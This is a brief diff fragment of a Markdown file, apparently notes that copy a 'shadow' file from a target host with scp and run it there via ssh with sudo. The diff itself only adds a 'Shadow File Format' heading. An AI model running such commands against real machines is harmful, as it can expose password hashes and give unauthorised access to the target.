@@ -22,3 +22,5 @@ scp user@target_ip:/tmp/shadow ./filename
  # clean up
 ssh user@target_ip "sudo /tmp/shadow"
 ```
+
+## Shadow File Format
